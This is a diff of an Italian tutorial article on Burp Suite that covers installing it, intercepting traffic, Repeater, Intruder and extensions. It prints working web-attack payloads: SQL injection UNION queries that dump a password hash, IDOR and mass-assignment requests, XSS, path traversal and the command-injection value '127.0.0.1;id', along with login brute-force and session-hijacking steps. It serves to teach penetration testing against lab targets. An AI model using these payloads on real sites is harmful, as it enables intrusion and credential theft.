@@ -1,7 +1,7 @@
 ---
-title: 'Burp Suite: Guida al Web Application Penetration Testing'
+title: "Burp Suite: cos'è, download e come usarlo (guida pratica)"
 slug: burp-suite
-description: 'Burp Suite: come usarlo nel web penetration testing: scopri Proxy, Repeater, Intruder e Scanner e come testare SQLi, XSS, CSRF, API, autenticazione e segreti.'
+description: "Burp Suite spiegato bene: cos'è, se è gratis, download, certificato e prima richiesta. Poi Repeater, Intruder, payload provati, estensioni e difese."
 image: /burp-suite-web-application-penetration-testing.webp
 draft: false
 date: 2026-02-05T00:00:00.000Z
@@ -16,1052 +16,292 @@ tags:
   - Web Application Security
   - Web Penetration Testing
 featured: true
+lastmod: 2027-01-01T00:00:00.000Z
 ---
+**Burp Suite è il programma che ti fa vedere e cambiare quello che il browser manda a un sito.** È lo strumento base di chi cerca falle nelle applicazioni web. Qui lo installi, fermi la prima richiesta e impari a trovare SQL injection, IDOR e altri errori con richieste provate.
 
-# Come Usare Burp Suite per il Penetration Testing Web
+## Cos'è Burp Suite e a cosa serve
 
-Burp Suite è lo strumento indispensabile per penetration testing di applicazioni web. Sviluppato da PortSwigger, Burp Suite è l'intercepting proxy più usato al mondo dai security researcher per trovare vulnerabilità in web app moderne.
+Burp Suite è un programma per controllare la sicurezza di siti, applicazioni web e API. Si mette **in mezzo fra il browser e il sito**: vedi ogni richiesta, la fermi, la cambi e guardi come risponde il server. Questo tipo di programma si chiama **proxy**. Lo sviluppa PortSwigger.
 
-Quando devi testare autenticazione, scoprire [SQL injection](/articoli/sqlmap/), identificare [XSS](/articoli/xss/), manipolare sessioni o analizzare API, Burp Suite è il tuo laboratorio completo. In questa guida impari a usare Burp Suite come un professionista: da configurazione base a exploitation avanzata con tecniche reali di penetration testing.
+![Burp Suite sta fra il browser e il sito](data:image/svg+xml;base64,PHN2ZyB2aWV3Qm94PSIwIDAgNTYwIDQxNiIgeG1sbnM9Imh0dHA6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiBmb250LWZhbWlseT0iQXJpYWwsIEhlbHZldGljYSwgc2Fucy1zZXJpZiIgZGF0YS1zcGVjPSJbJnF1b3Q7c2VxdWVuY2UmcXVvdDssIFsmcXVvdDtCcm93c2VyIHwgQnVycCBTdWl0ZSB8IFNpdG8mcXVvdDssICZxdW90OzEgJmd0OyAyIHwgUHJlenpvOiAxMDAmcXVvdDssICZxdW90OzIgJmd0OyAzIHwgUHJlenpvIGNhbWJpYXRvOiAxJnF1b3Q7LCAmcXVvdDszICZndDsgMiB8IFJpc3Bvc3RhIGRlbCBzZXJ2ZXImcXVvdDssICZxdW90OzIgJmd0OyAxIHwgUmlzcG9zdGEgZGEgbGVnZ2VyZSBvIGNhbWJpYXJlJnF1b3Q7XV0iPgogIDxkZWZzPgogICAgPG1hcmtlciBpZD0iYXJyb3ciIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZmZmZmYiLz4KICAgIDwvbWFya2VyPgogICAgPG1hcmtlciBpZD0iYXJyb3dSZWQiIHZpZXdCb3g9IjAgMCAxMCAxMCIgcmVmWD0iOSIgcmVmWT0iNSIgbWFya2VyV2lkdGg9IjgiIG1hcmtlckhlaWdodD0iOCIgb3JpZW50PSJhdXRvLXN0YXJ0LXJldmVyc2UiPgogICAgICA8cGF0aCBkPSJNMCwwIEwxMCw1IEwwLDEwIHoiIGZpbGw9IiNmZjAxMDMiLz4KICAgIDwvbWFya2VyPgogIDwvZGVmcz4KICA8cmVjdCB3aWR0aD0iNTYwIiBoZWlnaHQ9IjQxNiIgZmlsbD0iIzZiMDAwMSIvPgogIDxsaW5lIHgxPSIxMDEuMzMzIiB5MT0iNzUiIHgyPSIxMDEuMzMzIiB5Mj0iNDA0IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMSIgc3Ryb2tlLWRhc2hhcnJheT0iNiw0Ii8+CiAgPGxpbmUgeDE9IjI4MCIgeTE9Ijc1IiB4Mj0iMjgwIiB5Mj0iNDA0IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMSIgc3Ryb2tlLWRhc2hhcnJheT0iNiw0Ii8+CiAgPGxpbmUgeDE9IjQ1OC42NjciIHkxPSI3NSIgeDI9IjQ1OC42NjciIHkyPSI0MDQiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIxIiBzdHJva2UtZGFzaGFycmF5PSI2LDQiLz4KICA8cmVjdCB4PSIxMTEuNjQyIiB5PSI4OSIgd2lkdGg9IjE1OC4wNSIgaGVpZ2h0PSIzNSIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIxOTAuNjY3IiB5PSIxMTEiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPjEuIFByZXp6bzogMTAwPC90ZXh0PgogIDxsaW5lIHgxPSIxMDEuMzMzIiB5MT0iMTM4IiB4Mj0iMjc2IiB5Mj0iMTM4IiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSIyNTcuMTgxIiB5PSIxNjIiIHdpZHRoPSIyMjQuMzA0IiBoZWlnaHQ9IjM1IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjM2OS4zMzMiIHk9IjE4NCIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjYwMCIgZmlsbD0iI2ZmZmZmZiI+Mi4gUHJlenpvIGNhbWJpYXRvOiAxPC90ZXh0PgogIDxsaW5lIHgxPSIyODAiIHkxPSIyMTEiIHgyPSI0NTQuNjY3IiB5Mj0iMjExIiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSIyNTQuNjc4IiB5PSIyMzUiIHdpZHRoPSIyMjkuMzEyIiBoZWlnaHQ9IjM1IiByeD0iNiIgZmlsbD0iIzAwMDAwMCIvPgogIDx0ZXh0IHg9IjM2OS4zMzMiIHk9IjI1NyIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIxOCIgZm9udC13ZWlnaHQ9IjYwMCIgZmlsbD0iI2ZmZmZmZiI+My4gUmlzcG9zdGEgZGVsIHNlcnZlcjwvdGV4dD4KICA8bGluZSB4MT0iNDU4LjY2NyIgeTE9IjI4NCIgeDI9IjI4NCIgeTI9IjI4NCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjMiIG1hcmtlci1lbmQ9InVybCgjYXJyb3cpIi8+CiAgPHJlY3QgeD0iNjcuNzI5MSIgeT0iMzA4IiB3aWR0aD0iMjQ1Ljg3NSIgaGVpZ2h0PSI1OCIgcng9IjYiIGZpbGw9IiMwMDAwMDAiLz4KICA8dGV4dCB4PSIxOTAuNjY3IiB5PSIzMzAiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPjQuIFJpc3Bvc3RhIGRhIGxlZ2dlcmUgbzwvdGV4dD4KICA8dGV4dCB4PSIxOTAuNjY3IiB5PSIzNTMiIHRleHQtYW5jaG9yPSJtaWRkbGUiIGZvbnQtc2l6ZT0iMTgiIGZvbnQtd2VpZ2h0PSI2MDAiIGZpbGw9IiNmZmZmZmYiPmNhbWJpYXJlPC90ZXh0PgogIDxsaW5lIHgxPSIyODAiIHkxPSIzODAiIHgyPSIxMDUuMzMzIiB5Mj0iMzgwIiBzdHJva2U9IiNmZmZmZmYiIHN0cm9rZS13aWR0aD0iMyIgbWFya2VyLWVuZD0idXJsKCNhcnJvdykiLz4KICA8cmVjdCB4PSIyMCIgeT0iMjQiIHdpZHRoPSIxNjIuNjY3IiBoZWlnaHQ9IjUxIiByeD0iOCIgZmlsbD0iIzAwMDAwMCIgc3Ryb2tlPSIjZmZmZmZmIiBzdHJva2Utd2lkdGg9IjIiLz4KICA8dGV4dCB4PSIxMDEuMzMzIiB5PSI1Ni41IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjIwIiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIj5Ccm93c2VyPC90ZXh0PgogIDxyZWN0IHg9IjE5OC42NjciIHk9IjI0IiB3aWR0aD0iMTYyLjY2NyIgaGVpZ2h0PSI1MSIgcng9IjgiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIyIi8+CiAgPHRleHQgeD0iMjgwIiB5PSI1Ni41IiB0ZXh0LWFuY2hvcj0ibWlkZGxlIiBmb250LXNpemU9IjIwIiBmb250LXdlaWdodD0iNzAwIiBmaWxsPSIjZmZmZmZmIj5CdXJwIFN1aXRlPC90ZXh0PgogIDxyZWN0IHg9IjM3Ny4zMzMiIHk9IjI0IiB3aWR0aD0iMTYyLjY2NyIgaGVpZ2h0PSI1MSIgcng9IjgiIGZpbGw9IiMwMDAwMDAiIHN0cm9rZT0iI2ZmZmZmZiIgc3Ryb2tlLXdpZHRoPSIyIi8+CiAgPHRleHQgeD0iNDU4LjY2NyIgeT0iNTYuNSIgdGV4dC1hbmNob3I9Im1pZGRsZSIgZm9udC1zaXplPSIyMCIgZm9udC13ZWlnaHQ9IjcwMCIgZmlsbD0iI2ZmZmZmZiI+U2l0bzwvdGV4dD4KPC9zdmc+Cg==)
 
-## Cos'è Burp Suite e Perché Usarlo
+Serve perché un sito si fida spesso di quello che arriva dal browser. Un campo bloccato nella pagina non è bloccato nella richiesta: con Burp lo cambi e scopri se il server controlla davvero.
 
-Burp Suite è una piattaforma integrata per security testing di applicazioni web. Funziona come proxy HTTP/S tra browser e server, permettendoti di intercettare, analizzare e modificare traffico in tempo reale.
+| Strumento | Che cosa fa |
+| --- | --- |
+| **Proxy** | Ferma, mostra e registra le richieste |
+| **Repeater** | Rimanda una richiesta cambiata a mano |
+| **Intruder** | Prova in automatico una lista di valori |
+| **Decoder** | Traduce Base64, URL e altri formati |
+| **Comparer** | Mostra le differenze fra due risposte |
+| **Sequencer** | Controlla se i token sono prevedibili |
+| **Scanner** | Cerca vulnerabilità da solo, nella versione a pagamento |
 
-**Componenti principali:**
+## Burp Suite è gratis? Community e Professional
 
-* **Proxy**: Intercetta e modifica richieste/risposte HTTP/S
-* **Repeater**: Ripete e modifica richieste manualmente
-* **Intruder**: Automatizza attacchi (fuzzing, brute force)
-* **Scanner**: Identifica vulnerabilità automaticamente (Pro)
-* **Decoder**: Encoding/decoding (Base64, URL, hex)
-* **Comparer**: Confronta risposte per identificare differenze
-* **Sequencer**: Analizza qualità token randomness
-* **Extensions**: Marketplace con centinaia di plugin
+Sì, la **Community Edition** è gratuita e basta per imparare e per fare test a mano. La **Professional** costa 499 dollari, prezzo letto sul sito ufficiale il 1° gennaio 2027. L'abbonamento è personale e c'è una prova gratuita.
 
-**Burp Suite Community vs Professional:**
+| Funzione | Community | Professional |
+| --- | --- | --- |
+| Proxy, Repeater, Decoder, Comparer | Sì | Sì |
+| Intruder | Versione dimostrativa | Completo |
+| Salvare il progetto | No | Sì |
+| Scanner automatico | No | Sì |
+| Collaborator per le falle cieche | No | Sì |
+| Ricerca in tutto il progetto | No | Sì |
+| Estensioni | Quasi tutte | Tutte |
 
-| Feature            | Community (Free) | Professional |
-| ------------------ | ---------------- | ------------ |
-| Proxy intercept    | ✓                | ✓            |
-| Repeater           | ✓                | ✓            |
-| Intruder           | ✓ (limitato)     | ✓ (veloce)   |
-| Scanner            | ✗                | ✓            |
-| Extensions         | ✓                | ✓            |
-| Save/Restore state | ✗                | ✓            |
-| Active scan        | ✗                | ✓            |
-| Report generation  | ✗                | ✓            |
+Scegli la Professional se lavori per clienti: salvare il progetto e usare Collaborator fa risparmiare ore. Esiste anche **Burp Suite DAST**, pensata per le aziende che controllano molti siti in automatico.
 
-**Prezzo Professional:** \~$449/anno per utente
+### Burp Suite Professional license key e crack
 
-Per imparare usa Community Edition. Per penetration testing professionale, Pro è necessario per Scanner e Intruder veloce.
+La chiave di licenza arriva con l'abbonamento o con la prova gratuita. Le versioni «crack» su GitHub e forum sono un pessimo affare: dentro Burp passano password, cookie e dati dei clienti, e un programma modificato può copiarli.
 
-## Installazione e Setup Burp Suite
+## Burp Suite download e installazione
 
-### Installazione su Kali Linux
+Scaricalo da **portswigger.net**. Servono un sistema a 64 bit e almeno 4 GB di RAM, meglio 16 per i progetti grandi.
+
+| Sistema | Che cosa fare |
+| --- | --- |
+| Windows | Scarica l'installer, aprilo e segui i passaggi |
+| Mac | Scegli Intel o Apple Silicon. Il file JAR su Apple Silicon non va |
+| Linux | Scarica l'installer per la tua macchina, Intel o ARM |
+| Kali Linux | Installa il pacchetto `burpsuite` |
+
+Su Kali:
 
 ```bash
-# Burp Community già incluso in Kali
+sudo apt update
+sudo apt install burpsuite
 burpsuite
-
-# Oppure scarica Pro da PortSwigger
-wget https://portswigger.net/burp/releases/download?product=pro&version=latest&type=Linux
-chmod +x burpsuite_pro_linux_*.sh
-./burpsuite_pro_linux_*.sh
 ```
 
-### Installazione su Windows/Mac
+Al primo avvio scegli un progetto temporaneo, lascia le impostazioni proposte e premi **Start Burp**.
 
-1. Scarica installer da [https://portswigger.net/burp/communitydownload](https://portswigger.net/burp/communitydownload)
-2. Esegui installer (richiede Java JDK)
-3. Avvia Burp Suite
+## Come usare Burp Suite: la prima richiesta
 
-### First Launch Configuration
+Per iniziare non devi configurare niente: Burp ha un **browser già pronto**.
 
-**Al primo avvio:**
+1. Apri **Proxy → Intercept** e premi **Open Browser**.
+2. Vai su un sito di prova che hai il permesso di controllare.
+3. Attiva **Intercept on** e ricarica la pagina: la richiesta si ferma in Burp.
+4. Cambia un valore e premi **Forward** per mandarla, oppure **Drop** per buttarla.
+5. Torna su **Intercept off** e naviga normalmente.
 
-1. Start Burp
-2. "Temporary project" (Community) oppure "New project" (Pro)
-3. "Use Burp defaults"
-4. Click "Start Burp"
+Di solito lavorerai con l'intercettazione spenta. Tutto resta comunque in **Proxy → HTTP history**: usa ogni funzione del sito come un utente qualsiasi, poi rileggi le richieste con calma.
 
-**Burp Proxy default:** `127.0.0.1:8080`
+### Imposta lo scope prima di provare
 
-### Configurazione Browser
+Lo **scope** è l'elenco dei siti che puoi testare. Fai clic destro su una richiesta e scegli **Add to scope**, poi filtra la cronologia per vedere solo quelli. Così non mandi per sbaglio un attacco a un servizio esterno, come quello dei pagamenti.
 
-**Firefox (consigliato per pentest):**
+## Certificato Burp Suite per Firefox e Android
 
-1. Settings → Network Settings → Manual proxy configuration
-2. HTTP Proxy: `127.0.0.1` Port: `8080`
-3. Check "Also use this proxy for HTTPS"
-4. No proxy for: (vuoto)
+Con il browser di Burp salta questo passo. Serve solo se usi un altro browser o un telefono: senza il certificato di Burp, i siti HTTPS danno errore.
 
-**Oppure usa FoxyProxy extension:**
+**Firefox:**
 
-1. Installa FoxyProxy Standard
-2. Add proxy: 127.0.0.1:8080
-3. Nome: "Burp Suite"
-4. Attiva/disattiva con un click
+1. Nelle impostazioni di rete metti il proxy `127.0.0.1:8080`, anche per HTTPS.
+2. Con Burp aperto vai su `http://burpsuite` e scarica **CA Certificate**.
+3. Cerca **Certificates** nelle impostazioni, apri **View Certificates → Authorities** e premi **Import**.
+4. Spunta la fiducia per i siti web e riavvia Firefox.
 
-### Installazione Certificato CA
+**Android:** in Burp crea un listener raggiungibile dalla rete, poi nel Wi-Fi del telefono imposta come proxy l'IP del PC. Esporta il certificato in formato DER, con estensione `.der`, e installalo. Da **Android 7** in poi molte app non accettano i certificati aggiunti dall'utente e alcuni passaggi chiedono un telefono di prova con i permessi di root.
 
-Per intercettare HTTPS devi installare certificato Burp:
+> Usa un profilo del browser separato e togli il certificato quando hai finito. Chi avesse la chiave privata del tuo Burp potrebbe leggere il tuo traffico.
 
-**Step:**
+## Repeater: trovare le falle a mano
 
-1. Avvia Burp e proxy browser
-2. Naviga a: [http://burpsuite](http://burpsuite)
-3. Click "CA Certificate" → Download
-4. Firefox: Settings → Privacy & Security → Certificates → View Certificates
-5. Import → Seleziona burp-ca.crt
-6. Check "Trust this CA to identify websites"
+Repeater è lo strumento che userai di più. Dalla cronologia premi **Ctrl+R**, cambia una sola cosa, premi **Send** e confronta la risposta. Gli esempi vengono da un'applicazione di prova locale, vulnerabile apposta.
 
-**Verifica:** Naviga a `https://google.com` - se vedi traffico in Burp Proxy, setup completato.
+### SQL injection
 
-## Burp Proxy: Intercept e Analisi Traffico
+Un apice dopo il numero rompe la query, cioè la domanda che il sito fa al database:
 
-### Intercept Mode Base
+```http
+GET /product?id=1' HTTP/1.1
+Host: 127.0.0.1:8099
+```
 
-**Scenario:** Devi analizzare richiesta login per identificare parametri.
+```text
+HTTP/1.0 500 Internal Server Error
 
-1. Burp → Proxy → Intercept → Intercept is ON
-2. Browser → Vai a [https://target.com/login](https://target.com/login)
-3. Inserisci: username=admin, password=test123
-4. Submit form
-5. Burp intercetta richiesta PRIMA di inviarla al server
+OperationalError: unrecognized token: "'"
+```
 
-**Richiesta interceptata:**
+L'errore dice che il testo arriva al database senza controllo. Con `1 ORDER BY 4--` arriva un altro errore, quindi le colonne sono tre. A quel punto si chiedono i dati di un'altra tabella:
+
+```http
+GET /product?id=0%20UNION%20SELECT%20NULL,username,password%20FROM%20users-- HTTP/1.1
+Host: 127.0.0.1:8099
+```
+
+```text
+HTTP/1.0 200 OK
+
+admin: 5f4dcc3b5aa765d61d8327deb882cf99
+```
+
+È tornato l'utente admin con l'hash della password. In un test vero fermati appena hai la prova: non serve scaricare tutti gli utenti.
+
+### IDOR: vedere i dati di un altro
+
+Alice ha l'ordine 101. Cambia il numero in 102 e tieni la sua sessione:
+
+```http
+GET /api/orders/102 HTTP/1.1
+Host: 127.0.0.1:8099
+```
+
+```text
+{"id": 102, "owner": "bob", "total": 9}
+```
+
+Il server ha mostrato l'ordine di Bob. Questa falla si chiama **IDOR**: il sito controlla chi sei, ma non se quell'oggetto è tuo. Prova sempre con due account tuoi.
+
+### Mass assignment: diventare admin con un campo in più
+
+La pagina permette di cambiare solo il nome. Aggiungi a mano il campo del ruolo:
+
+```http
+POST /api/me HTTP/1.1
+Host: 127.0.0.1:8099
+Content-Type: application/json
+
+{"name":"alice","role":"admin"}
+```
+
+```text
+{"name": "alice", "role": "admin"}
+```
+
+Il server ha salvato tutto quello che ha ricevuto. Per trovare i nomi dei campi guarda le altre risposte dell'API: spesso li mostrano già.
+
+### Altri payload da provare in Repeater
+
+| Falla | Che cosa mandare | Segnale |
+| --- | --- | --- |
+| [XSS](/articoli/xss/) | `<img src=x onerror=alert(1)>` | Torna uguale nella pagina e il browser lo esegue |
+| [Path traversal](/articoli/path-traversal/) | `../../../../etc/hostname` | Vedi il contenuto del file |
+| [Command injection](/articoli/command-injection/) | `127.0.0.1;id` | Compare l'utente del server |
+| [CSRF](/articoli/csrf/) | La stessa richiesta senza token | Viene accettata lo stesso |
+| Controllo degli accessi | La stessa richiesta senza cookie | Ricevi i dati comunque |
+
+Nell'indirizzo ricorda di codificare spazi e simboli: seleziona il testo e premi **Ctrl+U**.
+
+## Intruder: provare una lista di valori
+
+Intruder ripete la stessa richiesta cambiando un punto, segnato con `§`. Mandagli la richiesta con **Ctrl+I**.
+
+| Tipo di attacco | Come lavora | Quando usarlo |
+| --- | --- | --- |
+| **Sniper** | Una lista, un punto alla volta | Cercare ID, file, parametri |
+| **Battering ram** | Lo stesso valore in tutti i punti | Nome utente ripetuto due volte |
+| **Pitchfork** | Più liste che avanzano insieme | Coppie già note di utente e password |
+| **Cluster bomb** | Tutte le combinazioni | Poche voci per lista, altrimenti esplode |
+
+Esempio: scoprire quali utenti esistono. Il punto da cambiare è il nome:
 
 ```http
 POST /login HTTP/1.1
-Host: target.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 35
-Cookie: session=abc123xyz
-
-username=admin&password=test123
-```
-
-**Azioni possibili:**
-
-* **Forward**: Invia richiesta al server
-* **Drop**: Elimina richiesta (non inviata)
-* **Action → Do intercept → Response to this request**: Intercetta anche risposta
-* Modifica manualmente parametri prima di Forward
-
-### Modifica Richiesta in Real-Time
-
-**Esempio - Parameter Tampering:**
-
-```http
-# Richiesta originale
-POST /api/user/update HTTP/1.1
-Host: target.com
-
-user_id=123&role=user&email=test@test.com
-
-# Modifica in Burp:
-user_id=123&role=admin&email=test@test.com
-
-# Forward → Se app non valida server-side, diventi admin!
-```
-
-**Esempio - Session Hijacking:**
-
-```http
-# Intercetta richiesta
-GET /profile HTTP/1.1
-Cookie: session=abc123
-
-# Sostituisci con session ID rubato
-Cookie: session=xyz789admin
-
-# Forward → Accedi come altro utente
-```
-
-### HTTP History
-
-Tutte le richieste passano per Proxy → HTTP History (anche con Intercept OFF).
-
-**Filtri utili:**
-
-1. Proxy → HTTP history
-2. Filter → Show only in-scope items (riduce noise)
-3. Filter → Hide CSS/images/etc (focus su API/endpoints)
-4. Cerca parametri interessanti: session, token, api\_key, debug
-
-**Uso pratico:**
-
-1. Naviga applicazione normalmente (Intercept OFF)
-2. Esplora tutte le funzionalità
-3. In HTTP history, analizza chiamate API
-4. Identifica endpoint interessanti per testing
-5. Send to Repeater per manual testing
-
-## Repeater: Manual Request Testing
-
-Repeater permette di inviare stessa richiesta ripetutamente modificando parametri.
-
-### Uso Base Repeater
-
-1. Proxy → HTTP history → Click richiesta interessante
-2. Right-click → Send to Repeater
-3. Repeater tab → Modifica richiesta
-4. Click "Send"
-5. Analizza response
-
-**Esempio - SQLi Testing:**
-
-**Richiesta originale:**
-
-```http
-GET /product?id=5 HTTP/1.1
-Host: target.com
-```
-
-**Test SQLi in Repeater:**
-
-```http
-# Test 1: Single quote
-GET /product?id=5' HTTP/1.1
-
-# Response: SQL error → Vulnerable!
-
-# Test 2: UNION injection
-GET /product?id=5 UNION SELECT NULL,username,password FROM users-- HTTP/1.1
-
-# Response: Database dump
-```
-
-**Esempio - XSS Testing:**
-
-```http
-# Richiesta POST form search
-POST /search HTTP/1.1
+Host: 127.0.0.1:8099
 Content-Type: application/x-www-form-urlencoded
 
-query=test
-
-# Test XSS payloads:
-query=<script>alert(1)</script>
-query=<img src=x onerror=alert(1)>
-query="><svg/onload=alert(1)>
+username=§admin§&password=x
 ```
 
-Analizza response per vedere se payload riflesso senza sanitizzazione.
+Nel laboratorio un utente vero risponde `Wrong password`, uno inventato `User not found`. Attenzione: qui stato e lunghezza sono **identici**, 200 e 14. Chi ordina solo per lunghezza non vede niente, quindi usa **Grep - Match** sul testo dell'errore.
 
-### Repeater Tabs e Organization
+Nella Community Intruder è rallentato. Per liste lunghe usa [ffuf](/articoli/ffuf/). E prima di provare password controlla il blocco degli account: pochi tentativi possono chiudere fuori gli utenti veri.
 
-```
-# Rinomina tabs per organizzazione
-Right-click tab → Rename → "SQLi Product ID"
-Right-click tab → Rename → "XSS Search Field"
+## Burp Suite e sqlmap insieme
 
-# Colora richieste per priorità
-Right-click request → Highlight → Red (high priority)
-```
-
-### Response Analysis
-
-**Panel response Repeater:**
-
-* Raw: HTTP response completo
-* Headers: Solo headers response
-* Hex: View in hex (per binary content)
-* Render: Renderizza HTML (preview come browser)
-
-**Cosa cercare:**
-
-* Error messages (SQL errors, stack traces)
-* Reflected input (XSS)
-* Sensitive data (API keys, tokens, credentials)
-* Different response codes
-* Response size/timing differences (blind injection indicators)
-
-## Intruder: Automated Attacks
-
-Intruder automatizza fuzzing e brute force. **Nota:** Community Edition è throttled (lento), Professional è veloce.
-
-### Attack Types
-
-| Type          | Descrizione                              | Uso                               |
-| ------------- | ---------------------------------------- | --------------------------------- |
-| Sniper        | Un payload alla volta, singola position  | Username enum, parameter fuzzing  |
-| Battering ram | Stesso payload in tutte positions        | Test stesso valore ovunque        |
-| Pitchfork     | Payload diversi in positions (parallelo) | Username+password da liste paired |
-| Cluster bomb  | Tutte combinazioni tra payload sets      | Brute force completo user+pass    |
-
-### Sniper Attack - Username Enumeration
-
-**Scenario:** Identifica username validi da response differente.
-
-1. Intercetta richiesta login
-2. Send to Intruder
-3. Intruder → Positions → Clear § (rimuovi markers auto)
-4. Seleziona solo username → Add § → username=§admin§
-5. Payloads → Load usernames.txt
-6. Start attack
-
-**Richiesta template:**
-
-```http
-POST /login HTTP/1.1
-
-username=§admin§&password=wrongpass
-```
-
-**Analizza risultati:**
-
-| Payload | Status | Length | Response         |
-| ------- | ------ | ------ | ---------------- |
-| admin   | 200    | 1523   | Invalid password |
-| root    | 200    | 1523   | Invalid password |
-| test    | 200    | 1421   | User not found   |
-| john    | 200    | 1523   | Invalid password |
-
-**Conclusione:** Username validi hanno Length 1523 ("Invalid password"), invalidi hanno 1421 ("User not found").
-
-### Cluster Bomb - Password Brute Force
-
-**Scenario:** Brute force login con username e password da wordlist.
-
-1. Intruder → Positions
-2. Attack type: Cluster bomb
-3. Set positions: username=§user§\&password=§pass§
-4. Payload set 1 (username): Load users.txt
-5. Payload set 2 (password): Load passwords.txt
-6. Start attack
-
-**Genera tutte combinazioni:**
-
-```
-admin:password123
-admin:admin
-admin:123456
-user:password123
-user:admin
-...
-```
-
-**Identifica successo:**
-
-* Status 302 (redirect post-login)
-* Diversa response length
-* Presenza "Welcome" in response
-
-### Intruder Payloads Customization
-
-**Payload processing:**
-
-```
-Intruder → Payloads → Payload Processing
-
-- Add prefix: admin_
-- Add suffix: _2024
-- Case modification: Uppercase first char
-- Encode: URL-encode
-- Hash: MD5/SHA256
-```
-
-**Esempio:**
-
-Input wordlist: password
-Processing: Uppercase first + Add suffix \_2024
-Output: Password\_2024
-
-### Grep Extract
-
-Estrai dati specifici da responses:
-
-1. Intruder → Options → Grep - Extract
-2. Load sample response
-3. Seleziona token/data da estrarre
-4. OK
-
-**Uso:** Estrarre CSRF token da ogni response per attacchi stateful.
-
-## Scanner: Automated Vulnerability Discovery (Pro Only)
-
-Scanner automatico identifica vulnerabilità comuni. **Solo Burp Professional.**
-
-### Passive Scan
-
-Scanner passivo analizza traffico Proxy senza inviare richieste aggiuntive.
-
-**Identifica:**
-
-* Sensitive data in responses (password, API keys)
-* Missing security headers (CSP, HSTS, X-Frame-Options)
-* Cookie insicuri (no HttpOnly, no Secure)
-* Information disclosure
-
-**Sempre attivo in background.**
-
-### Active Scan
-
-Active scan invia payloads per testare vulnerabilità.
-
-**Uso:**
-
-1. Proxy → HTTP history → Right-click richiesta
-2. Do active scan
-3. Scan queue → Monitor progress
-4. Dashboard → View issues found
-
-**Vulnerabilità testate:**
-
-* [SQL Injection](/articoli/sqlmap/)
-* [XSS](/articoli/xss/) (reflected, stored, DOM)
-* [CSRF](/articoli/csrf/)
-* XXE (XML External Entity)
-* SSRF (Server-Side Request Forgery)
-* Path traversal
-* Command injection
-* Deserialization
-* Open redirects
-
-### Scan Configuration
-
-```
-Scanner → Scan configuration
-
-- Crawl strategy: Normal / Fast / Thorough
-- Audit optimization: Fast / Normal / Thorough
-- Issues reported: All / Certain confidence
-```
-
-**Best practice:**
-
-* Scan limitato: Fast scan su ampio scope
-* Scan approfondito: Thorough su endpoints critici
-* Combina: Passive always ON + Active selettivo
-
-## Extensions: Potenziare Burp Suite
-
-Burp Extender marketplace ha centinaia di plugin essenziali.
-
-### Extensions Must-Have
-
-**Installazione:**
-
-```
-Extender → BApp Store → Search → Install
-```
-
-**Top Extensions:**
-
-| Extension                          | Funzione                                   |
-| ---------------------------------- | ------------------------------------------ |
-| **Logger++**                       | Advanced logging, ricerca, filtri          |
-| **Autorize**                       | Testa authorization/access control         |
-| **Turbo Intruder**                 | Intruder più veloce con script Python      |
-| **Upload Scanner**                 | Testa upload vulnerabilità                 |
-| **Active Scan++**                  | Scan aggiuntivi (SSRF, template injection) |
-| **Param Miner**                    | Scopre parametri nascosti                  |
-| **JWT Editor**                     | Manipola JSON Web Token                    |
-| **Retire.js**                      | Identifica librerie JS vulnerabili         |
-| **Software Vulnerability Scanner** | CVE identification                         |
-| **Collaborator Everywhere**        | SSRF/XXE detection avanzata                |
-
-### Logger++ Setup
-
-**Dopo installazione:**
-
-1. Logger++ tab
-2. Configure columns (URL, Method, Status, Length, Response time)
-3. Filter expressions (advanced search)
-4. Export to CSV per reporting
-
-**Advanced filter example:**
-
-```
-# Mostra solo POST con response >5000 bytes
-Request.Method == "POST" && Response.Length > 5000
-
-# Mostra solo errori 500
-Status == 500
-
-# Mostra solo JSON responses
-Response.Headers CONTAINS "application/json"
-```
-
-### Autorize - Testing Access Control
-
-**Scenario:** Verifica se user standard può accedere a funzioni admin.
-
-1. Installa Autorize extension
-2. Autorize tab → Get cookie di utente LOW privilege
-3. Naviga app come utente HIGH privilege
-4. Autorize testa automaticamente ogni richiesta con LOW cookie
-5. Identifica access control failures (response identica = vulnerable)
-
-**Output:**
-
-| URL          | High Priv | Low Priv | Status                   |
-| ------------ | --------- | -------- | ------------------------ |
-| /admin/users | 200       | 200      | FAIL - No access control |
-| /api/delete  | 200       | 403      | OK - Access denied       |
-
-### Turbo Intruder - Advanced Fuzzing
-
